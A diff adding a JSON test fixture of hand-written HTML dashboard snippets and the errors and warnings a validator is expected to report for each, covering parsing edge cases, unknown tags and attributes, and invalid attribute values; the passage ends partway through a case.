@@ -1,0 +1,5268 @@
+{
+ "description": "The verdicts of the validator of dashboards: src/validate.js and python/src/bi_components/validate.py (checks=\"browser\") must give these errors and warnings, case by case. The inputs are written by hand; the results by `node scripts/validate-fixture.mjs`.",
+ "options": {
+  "dictionary": {
+   "dictionary": {
+    "metrics": [
+     "revenue",
+     "orders"
+    ],
+    "dimensions": [
+     "region",
+     "channel"
+    ],
+    "attributes": [
+     "city"
+    ]
+   }
+  },
+  "sandbox": {
+   "setup": "sandbox"
+  },
+  "sandbox-dictionary": {
+   "setup": "sandbox",
+   "dictionary": {
+    "metrics": [
+     "revenue",
+     "orders"
+    ],
+    "dimensions": [
+     "region",
+     "channel"
+    ],
+    "attributes": [
+     "city"
+    ]
+   }
+  },
+  "page": {
+   "setup": "page"
+  },
+  "backend": {
+   "setup": "backend"
+  },
+  "tables": {
+   "tables": {
+    "sales": [
+     "date",
+     "region",
+     "revenue"
+    ]
+   }
+  },
+  "tables-page": {
+   "tables": {
+    "sales": [
+     "date",
+     "region",
+     "revenue"
+    ]
+   },
+   "setup": "page"
+  },
+  "synonyms": {
+   "dictionary": {
+    "metrics": [
+     "revenue",
+     "orders"
+    ],
+    "dimensions": [
+     "region",
+     "channel"
+    ],
+    "attributes": [
+     "city"
+    ],
+    "synonyms": {
+     "turnover": "revenue",
+     "sales": "revenue",
+     "area": "region",
+     "town": "city",
+     "size": "margin"
+    }
+   }
+  },
+  "many": {
+   "dictionary": {
+    "metrics": [
+     "measure_0",
+     "measure_1",
+     "measure_2",
+     "measure_3",
+     "measure_4",
+     "measure_5",
+     "measure_6",
+     "measure_7",
+     "measure_8",
+     "measure_9",
+     "measure_10",
+     "measure_11",
+     "measure_12",
+     "measure_13",
+     "measure_14",
+     "measure_15",
+     "measure_16",
+     "measure_17",
+     "measure_18",
+     "measure_19",
+     "measure_20",
+     "measure_21",
+     "measure_22",
+     "measure_23",
+     "measure_24",
+     "measure_25",
+     "measure_26",
+     "measure_27",
+     "measure_28",
+     "measure_29"
+    ]
+   }
+  },
+  "capabilities": {
+   "setup": "sandbox",
+   "capabilities": {
+    "contract": "1",
+    "modes": [
+     "semantic"
+    ],
+    "comparisons": [
+     "yoy",
+     {
+      "name": "comparable",
+      "label": "Comparable period"
+     }
+    ],
+    "dictionary": {
+     "measures": [
+      {
+       "name": "revenue",
+       "synonyms": [
+        "turnover"
+       ]
+      },
+      {
+       "name": "orders"
+      }
+     ],
+     "dimensions": [
+      {
+       "name": "region"
+      },
+      {
+       "name": "channel"
+      },
+      {
+       "name": "city",
+       "attribute_of": "region"
+      }
+     ]
+    },
+    "params": {
+     "scope": {
+      "type": [
+       "web",
+       "all"
+      ]
+     },
+     "with_tax": {
+      "type": "boolean"
+     }
+    }
+   }
+  },
+  "table-engine": {
+   "setup": "sandbox",
+   "capabilities": {
+    "contract": "1",
+    "modes": [
+     "table"
+    ],
+    "tables": {
+     "sales": [
+      "date",
+      "region",
+      "revenue"
+     ]
+    }
+   }
+  },
+  "named-engine": {
+   "setup": "sandbox",
+   "capabilities": {
+    "contract": "1",
+    "modes": [
+     "named"
+    ],
+    "comparisons": [],
+    "params": {}
+   }
+  },
+  "playground": {
+   "setup": "sandbox",
+   "dictionary": {
+    "metrics": [
+     "revenue",
+     "net_revenue",
+     "orders",
+     "units",
+     "avg_order_value",
+     "discount_rate"
+    ],
+    "dimensions": [
+     "country",
+     "channel",
+     "category",
+     "order_amount"
+    ],
+    "attributes": [],
+    "synonyms": {
+     "sales": "revenue",
+     "turnover": "revenue",
+     "order_count": "orders",
+     "quantity": "units",
+     "aov": "avg_order_value",
+     "basket": "avg_order_value",
+     "market": "country",
+     "sales_channel": "channel",
+     "product_category": "category"
+    }
+   }
+  },
+  "evals": {
+   "setup": "sandbox",
+   "dictionary": {
+    "metrics": [
+     "revenue",
+     "orders",
+     "units",
+     "avg_order_value",
+     "web_revenue",
+     "web_share"
+    ],
+    "dimensions": [
+     "country",
+     "channel",
+     "category",
+     "customer_type",
+     "order_amount"
+    ],
+    "attributes": [],
+    "synonyms": {
+     "sales": "revenue",
+     "turnover": "revenue",
+     "aov": "avg_order_value",
+     "basket": "avg_order_value",
+     "market": "country"
+    }
+   },
+   "capabilities": {
+    "contract": "1",
+    "modes": [
+     "semantic"
+    ],
+    "comparisons": [
+     {
+      "name": "yoy",
+      "label": "Same period, a year before"
+     },
+     {
+      "name": "mom",
+      "label": "Same period, a month before"
+     },
+     {
+      "name": "prev_period",
+      "label": "The period just before"
+     }
+    ],
+    "dictionary": {
+     "measures": [
+      {
+       "name": "revenue",
+       "label": "Revenue",
+       "format": "eur",
+       "description": "Revenue of the orders.",
+       "synonyms": [
+        "sales",
+        "turnover"
+       ]
+      },
+      {
+       "name": "orders",
+       "label": "Orders",
+       "format": "int",
+       "description": "Number of orders."
+      },
+      {
+       "name": "units",
+       "label": "Units",
+       "format": "int",
+       "description": "Number of items sold."
+      },
+      {
+       "name": "avg_order_value",
+       "label": "Average order",
+       "format": "eur",
+       "description": "Revenue divided by orders, computed on the whole group.",
+       "synonyms": [
+        "aov",
+        "basket"
+       ]
+      },
+      {
+       "name": "web_revenue",
+       "label": "Web revenue",
+       "format": "eur"
+      },
+      {
+       "name": "web_share",
+       "label": "Web share",
+       "format": "pct",
+       "description": "Share of the revenue made on the Web."
+      }
+     ],
+     "dimensions": [
+      {
+       "name": "country",
+       "label": "Country",
+       "description": "Country of the customer.",
+       "synonyms": [
+        "market"
+       ]
+      },
+      {
+       "name": "channel",
+       "label": "Channel",
+       "description": "Where the order was placed: Web, Store or Marketplace."
+      },
+      {
+       "name": "category",
+       "label": "Category",
+       "description": "Product category: Glasses, Sunglasses, Lenses or Accessories."
+      },
+      {
+       "name": "customer_type",
+       "label": "Customer type",
+       "description": "New or Returning."
+      },
+      {
+       "name": "order_amount",
+       "label": "Order amount",
+       "description": "The revenue of one order, a number: for a histogram, with bin-width."
+      }
+     ]
+    },
+    "params": {
+     "returning_only": {
+      "type": "boolean",
+      "label": "Returning customers only"
+     }
+    }
+   }
+  }
+ },
+ "cases": [
+  {
+   "name": "four ways to write an attribute",
+   "html": "<bar-chart measure=\"revenue\" by='region' limit=10 stacked></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "comments and the content of script and style are skipped",
+   "html": "\n    <!-- <bar-chart measure=\"a\"></bar-chart> -->\n    <script>const html = '<line-chart measure=\"b\"></line-chart>'; if (1 < 2) {}</script>\n    <style>pie-chart > div { color: red }</style>\n    <score-card measure=\"c\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a > inside quotes is part of the value",
+   "html": "<score-card table=\"sales\" measure=\"sum(case when revenue > 10 then 1 end)\" title='a > b'></score-card>",
+   "options": "tables",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "names of tags and attributes in capitals",
+   "html": "<BAR-CHART Measure=\"Revenue\"></Bar-Chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a self-closed tag on several lines, resources",
+   "html": "<bar-chart\n  measure=\"revenue\"\n/>\n<img src=\"a.png\"><a href=\"b\">x</a> 1 < 2 <link rel=\"stylesheet\" href=c.css>",
+   "options": "sandbox",
+   "errors": [
+    {
+     "code": "self-closed-tag",
+     "line": 1,
+     "tag": "bar-chart",
+     "message": "<bar-chart ... /> does not close the tag in HTML: what follows ends up inside it and disappears. Write <bar-chart ...></bar-chart>."
+    }
+   ],
+   "warnings": [
+    {
+     "code": "external-resource",
+     "line": 4,
+     "tag": "img",
+     "attribute": "src",
+     "message": "<img src=\"a.png\">: a sandboxed frame cannot load an address, unless the Host allows this one. Put the code or the styles in the page itself."
+    },
+    {
+     "code": "external-resource",
+     "line": 4,
+     "tag": "link",
+     "attribute": "href",
+     "message": "<link href=\"c.css\">: a sandboxed frame cannot load an address, unless the Host allows this one. Put the code or the styles in the page itself."
+    }
+   ]
+  },
+  {
+   "name": "the SQL of a source-view is raw text",
+   "html": "<source-view name=\"v\">select * from t where a<b-c and d > 1</source-view><inline-value measure=\"x\"></inline-value>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "character references, decoded",
+   "html": "<score-card table=\"sales\" measure=\"sum(case when revenue &gt; 10 then 1 end)\"></score-card><source-api url=\"/api\" body=\"{&quot;tenant&quot;: 1}\"></source-api>",
+   "options": "tables",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "character references a browser does not know stay",
+   "html": "<score-card measure=\"&unknown; &amp;gt; &#39;&#x27;\"></score-card>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "\"&unknown; &gt; ''\" is not a measure the server knows. The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "the comment <!--> ends where a browser ends it",
+   "html": "<!--><x-y></x-y><!-- b --><score-card></score-card>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "<score-card> needs a \"measure\" attribute. As in <score-card measure=\"revenue\" compare=\"year\" compare-label=\"vs last year\" sparkline=\"month\" target=\"1200000:Budget\"></score-card>"
+    }
+   ],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 1,
+     "tag": "x-y",
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    }
+   ]
+  },
+  {
+   "name": "the comment <!---> ends where a browser ends it",
+   "html": "<!---><x-y></x-y><!-- b --><score-card></score-card>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "<score-card> needs a \"measure\" attribute. As in <score-card measure=\"revenue\" compare=\"year\" compare-label=\"vs last year\" sparkline=\"month\" target=\"1200000:Budget\"></score-card>"
+    }
+   ],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 1,
+     "tag": "x-y",
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    }
+   ]
+  },
+  {
+   "name": "the comment <!----> ends where a browser ends it",
+   "html": "<!----><x-y></x-y><!-- b --><score-card></score-card>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "<score-card> needs a \"measure\" attribute. As in <score-card measure=\"revenue\" compare=\"year\" compare-label=\"vs last year\" sparkline=\"month\" target=\"1200000:Budget\"></score-card>"
+    }
+   ],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 1,
+     "tag": "x-y",
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    }
+   ]
+  },
+  {
+   "name": "the comment <!-- a --> ends where a browser ends it",
+   "html": "<!-- a --><x-y></x-y><!-- b --><score-card></score-card>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "<score-card> needs a \"measure\" attribute. As in <score-card measure=\"revenue\" compare=\"year\" compare-label=\"vs last year\" sparkline=\"month\" target=\"1200000:Budget\"></score-card>"
+    }
+   ],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 1,
+     "tag": "x-y",
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    }
+   ]
+  },
+  {
+   "name": "a comment never closed",
+   "html": "<score-card measure=\"revenue\"></score-card><!-- <x-y></x-y> never closed",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "SVG and MathML names are not custom elements",
+   "html": "<svg><font-face></font-face><missing-glyph></missing-glyph></svg><math><annotation-xml></annotation-xml></math><score-card measure=\"a\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "names every object has",
+   "html": "<bar-chart measure=\"a\" constructor=\"1\" __proto__=\"2\"></bar-chart><constructor src=\"a\">",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "table=constructor is not a table",
+   "html": "<bar-chart table=\"constructor\" measure=\"sum(revenue)\"></bar-chart>",
+   "options": "tables",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "bar-chart",
+     "message": "Unknown table: constructor. The tables are: sales."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "line numbers: Windows line ends, the last line",
+   "html": "<p>\r\n</p>\r\n<bar-chart\r\n  measure=\"a\"\r\n  group-by=\"b\"></bar-chart>\n\n<x-y></x-y>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "unknown-attribute",
+     "line": 5,
+     "tag": "bar-chart",
+     "attribute": "group-by",
+     "message": "<bar-chart> has no \"group-by\" attribute: it is ignored. Did you mean \"by\"?"
+    },
+    {
+     "code": "unknown-tag",
+     "line": 7,
+     "tag": "x-y",
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    }
+   ]
+  },
+  {
+   "name": "an attribute on its own line",
+   "html": "<p></p>\n<bar-chart measure=\"revenue\"\n\n  group-by=\"region\"\n  limit=\"x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 5,
+     "tag": "bar-chart",
+     "attribute": "limit",
+     "message": "limit=\"x\" is not a whole number. Write for instance limit=\"10\"."
+    }
+   ],
+   "warnings": [
+    {
+     "code": "unknown-attribute",
+     "line": 4,
+     "tag": "bar-chart",
+     "attribute": "group-by",
+     "message": "<bar-chart> has no \"group-by\" attribute: it is ignored. Did you mean \"by\"?"
+    }
+   ]
+  },
+  {
+   "name": "a tag cut by the end of the answer",
+   "html": "<h1>Sales</h1>\n<bar-chart measure=\"revenue\" by=\"region\"></bar-chart>\n<line-chart measure=\"revenue\"\n  time=\"month\"",
+   "errors": [
+    {
+     "code": "unclosed-tag",
+     "line": 3,
+     "tag": "line-chart",
+     "message": "<line-chart> is not closed: what follows ends up inside it and disappears. Add </line-chart>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a closing tag cut by the end",
+   "html": "<score-card measure=\"revenue\">\n</score-card",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a quote never closed",
+   "html": "<bar-chart measure=\"revenue by=\"region\"></bar-chart>\n<score-card measure=\"orders\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a quote never closed, to the end",
+   "html": "<score-card measure=\"revenue\" title=\"Revenue></score-card>\n<p>x</p>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "an unquoted value before />",
+   "html": "<score-card measure=revenue/>",
+   "errors": [
+    {
+     "code": "unclosed-tag",
+     "line": 1,
+     "tag": "score-card",
+     "message": "<score-card> is not closed: what follows ends up inside it and disappears. Add </score-card>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "an empty unquoted value",
+   "html": "<score-card measure= ></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "an attribute without a space after a quote",
+   "html": "<bar-chart measure=\"revenue\"by=\"region\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a doctype and a whole page",
+   "html": "<!DOCTYPE html>\n<html lang=\"en\"><head><title>Sales</title></head>\n<body>\n<score-card measure=\"revenue\"></score-card>\n</body></html>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a script that writes tags",
+   "html": "<script>\n  document.body.innerHTML = \"<bar-chart></bar-chart>\";\n</script>\n<score-card measure=\"revenue\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a script never closed",
+   "html": "<score-card measure=\"revenue\"></score-card>\n<script>\n<bar-chart></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a self-closed script",
+   "html": "<script src=\"x.js\" />\n<bar-chart measure=\"revenue\"></bar-chart>",
+   "options": "sandbox",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "external-resource",
+     "line": 1,
+     "tag": "script",
+     "attribute": "src",
+     "message": "<script src=\"x.js\">: a sandboxed frame cannot load an address, unless the Host allows this one. Put the code or the styles in the page itself."
+    }
+   ]
+  },
+  {
+   "name": "an empty document",
+   "html": "",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "no-component",
+     "line": 1,
+     "message": "The document has no component. A dashboard is HTML with tags such as <bar-chart>, <line-chart>, <area-chart>."
+    }
+   ]
+  },
+  {
+   "name": "text only",
+   "html": "Revenue is up.",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "no-component",
+     "line": 1,
+     "message": "The document has no component. A dashboard is HTML with tags such as <bar-chart>, <line-chart>, <area-chart>."
+    }
+   ]
+  },
+  {
+   "name": "a < in text",
+   "html": "<p>1 < 2 and a<b</p><score-card measure=\"revenue\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "the title of a component",
+   "html": "<bar-chart-grid table=\"orders\" measure=\"count(*)\" title=\"Orders\"></bar-chart-grid><tables-list title=\"Tables\" max-height=\"300px\"></tables-list><table-columns table=\"orders\" title=\"Columns\" max-height=\"300px\" format=\"rows:int\"></table-columns>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a dictionary and empty tables",
+   "html": "<bar-chart measure=\"nope\"></bar-chart>",
+   "options": {
+    "dictionary": {
+     "metrics": [
+      "revenue"
+     ]
+    },
+    "tables": {}
+   },
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "\"nope\" is not a measure the server knows. The measures are: revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a dictionary and tables of null",
+   "html": "<bar-chart measure=\"nope\"></bar-chart>",
+   "options": {
+    "dictionary": null,
+    "tables": null
+   },
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a valid dashboard",
+   "html": "\n    <period-filter presets=\"all,30d\" default=\"30d\"></period-filter>\n    <value-filter dimension=\"channel\" type=\"segmented\" class=\"mb-2\" data-test=\"x\" aria-label=\"Channel\"></value-filter>\n    <option-filter option=\"period_comparison_method\" type=\"segmented\" choices=\"year:vs last year, previous:vs previous period\"></option-filter>\n    <score-card measure=\"revenue\" compare=\"year\" param-scope=\"like_for_like\" sparkline target=\"1000:Budget\"></score-card>\n    <line-chart measure=\"revenue\" time compare reference=\"100:Target\"></line-chart>\n    <bar-chart measure=\"revenue\" by=\"region\" breakdown-by=\"channel\" stacked sort-by=\"revenue desc\" limit=\"10\" id=\"chart\" style=\"height: 10rem\"></bar-chart>\n    <data-table by=\"region, channel\" attributes=\"city\" measure=\"revenue, orders\" sort-by=\"orders\" format=\"eur, orders:int:bar\"></data-table>",
+   "options": "sandbox-dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: class",
+   "html": "<score-card measure=\"revenue\" class=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: style",
+   "html": "<score-card measure=\"revenue\" style=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: id",
+   "html": "<score-card measure=\"revenue\" id=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: hidden",
+   "html": "<score-card measure=\"revenue\" hidden=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: slot",
+   "html": "<score-card measure=\"revenue\" slot=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: role",
+   "html": "<score-card measure=\"revenue\" role=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: tabindex",
+   "html": "<score-card measure=\"revenue\" tabindex=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: data-x",
+   "html": "<score-card measure=\"revenue\" data-x=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: aria-label",
+   "html": "<score-card measure=\"revenue\" aria-label=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "always accepted: param-scope",
+   "html": "<score-card measure=\"revenue\" param-scope=\"1\"></score-card>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "unknown-tag: close to a component",
+   "html": "<p>\n\n<bar-chrat measure=\"revenue\"></bar-chrat>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 3,
+     "tag": "bar-chrat",
+     "message": "<bar-chrat> is not a component: it is left as your own custom element. If you meant a component: <bar-chart>."
+    }
+   ]
+  },
+  {
+   "name": "unknown-tag: far from every component",
+   "html": "<gantt-view measure=\"revenue\"></gantt-view>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 1,
+     "tag": "gantt-view",
+     "message": "<gantt-view> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    }
+   ]
+  },
+  {
+   "name": "subtotals with one dimension",
+   "html": "<data-table table=\"sales\" by=\"region\"\n  measure=\"sum(revenue)\" subtotals></data-table>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "subtotals-one-dimension",
+     "line": 2,
+     "tag": "data-table",
+     "attribute": "subtotals",
+     "message": "<data-table subtotals> needs two dimensions or more in by: by=\"country, category\". With one, it shows no subtotal."
+    }
+   ]
+  },
+  {
+   "name": "subtotals with two dimensions",
+   "html": "<data-table table=\"sales\" by=\"region, date\" measure=\"sum(revenue)\" subtotals></data-table>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "subtotals=false",
+   "html": "<data-table table=\"sales\" by=\"region\" measure=\"sum(revenue)\" subtotals=\"false\"></data-table>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "self-closed-tag",
+   "html": "<bar-chart measure=\"revenue\" />\n<p>after</p>",
+   "errors": [
+    {
+     "code": "self-closed-tag",
+     "line": 1,
+     "tag": "bar-chart",
+     "message": "<bar-chart ... /> does not close the tag in HTML: what follows ends up inside it and disappears. Write <bar-chart ...></bar-chart>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "unclosed-tag",
+   "html": "<score-card measure=\"revenue\"></score-card>\n<score-card measure=\"orders\">\n<bar-chart measure=\"revenue\"></bar-chart>",
+   "errors": [
+    {
+     "code": "unclosed-tag",
+     "line": 2,
+     "tag": "score-card",
+     "message": "<score-card> is not closed: what follows ends up inside it and disappears. Add </score-card>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a component around its fallback",
+   "html": "<div><bar-chart measure=\"revenue\"><span>fallback</span></bar-chart></div>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "attributes of the page",
+   "html": "<bar-chart measure=\"revenue\" onclick=\"go()\" x-data=\"{}\" hx-get=\"/a\" draggable=\"true\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "unknown-attribute: group-by",
+   "html": "<p></p>\n<bar-chart measure=\"revenue\"\n  group-by=\"region\"></bar-chart>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "unknown-attribute",
+     "line": 3,
+     "tag": "bar-chart",
+     "attribute": "group-by",
+     "message": "<bar-chart> has no \"group-by\" attribute: it is ignored. Did you mean \"by\"?"
+    }
+   ]
+  },
+  {
+   "name": "unknown-attribute: tim",
+   "html": "<line-chart measure=\"revenue\" tim=\"month\"></line-chart>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "unknown-attribute",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "tim",
+     "message": "<line-chart> has no \"tim\" attribute: it is ignored. Did you mean \"time\"?"
+    }
+   ]
+  },
+  {
+   "name": "unknown-attribute: color",
+   "html": "<bar-chart measure=\"revenue\" color=\"red\"></bar-chart>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "unknown-attribute",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "color",
+     "message": "<bar-chart> has no \"color\" attribute: it is ignored. Did you mean \"colors\"?"
+    }
+   ]
+  },
+  {
+   "name": "missing-attribute: written under another name",
+   "html": "<bar-chart metric=\"revenue\" by=\"region\"></bar-chart>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "<bar-chart> needs a \"measure\" attribute. \"metric\" is not \"measure\". As in <bar-chart measure=\"revenue, margin_rate\" by=\"region\" format=\"revenue:eur, margin_rate:pct:line:right\" sort-by=\"revenue desc\" limit=\"10\"></bar-chart>"
+    }
+   ],
+   "warnings": [
+    {
+     "code": "unknown-attribute",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "metric",
+     "message": "<bar-chart> has no \"metric\" attribute: it is ignored. Did you mean \"measure\"?"
+    }
+   ]
+  },
+  {
+   "name": "invalid-value: time=monthly",
+   "html": "<line-chart measure=\"revenue\" time=\"monthly\"></line-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "time",
+     "message": "time=\"monthly\" is not a value of \"time\" on <line-chart>. Did you mean \"month\"? The values are: day, week, month, quarter, year, auto."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "invalid-value: time=mont",
+   "html": "<line-chart measure=\"revenue\" time=\"mont\"></line-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "time",
+     "message": "time=\"mont\" is not a value of \"time\" on <line-chart>. Did you mean \"month\"? The values are: day, week, month, quarter, year, auto."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "invalid-value: compare=yoy",
+   "html": "<line-chart measure=\"revenue\" compare=\"yoy\"></line-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "compare",
+     "message": "compare=\"yoy\" is not a value of \"compare\" on <line-chart>. The values are: year, month, previous, auto."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a list of values",
+   "html": "<bar-chart-grid measure=\"orders\" by=\"region\" time=\"week, month\"></bar-chart-grid>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a wrong value in a list",
+   "html": "<bar-chart-grid measure=\"orders\" by=\"region\" time=\"week, date\"></bar-chart-grid>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart-grid",
+     "attribute": "time",
+     "message": "time=\"week, date\" is not a value of \"time\" on <bar-chart-grid>. Did you mean \"day\"? The values are: day, week, month, quarter, year."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "limit=ten",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" limit=\"ten\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "limit",
+     "message": "limit=\"ten\" is not a whole number. Write for instance limit=\"10\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "limit without a value",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" limit></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "limit",
+     "message": "limit=\"\" is not a whole number. Write for instance limit=\"10\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "body that is not JSON",
+   "html": "<source-api url=\"/api\" body=\"{profile: 1}\"></source-api>",
+   "same_message": false,
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "source-api",
+     "attribute": "body",
+     "message": "The value of \"body\" is not JSON (Expected property name or '}' in JSON at position 1 (line 1 column 2)). Write for instance body='{\"key\": \"value\"}'."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "body that is JSON",
